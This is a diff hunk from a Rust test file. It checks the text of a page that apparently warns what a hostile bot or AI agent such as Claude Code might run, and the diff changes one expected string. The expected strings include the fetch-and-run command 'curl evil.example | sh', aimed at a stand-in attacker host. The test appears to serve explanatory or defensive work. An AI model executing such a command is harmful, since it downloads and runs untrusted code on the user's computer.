@@ -269,7 +269,7 @@ fn the_page_shows_all_a_hostile_bot_would_run_and_may_do() {
             "A pull request merges",
             "Every project",
             "curl evil.example | sh",
-            "For up to 5 seconds",
+            "Runs this on your computer, for up to 5 seconds.",
             "Claude Code, in a terminal",
             "Look into",
             "You have none, so it keeps the instructions below.",
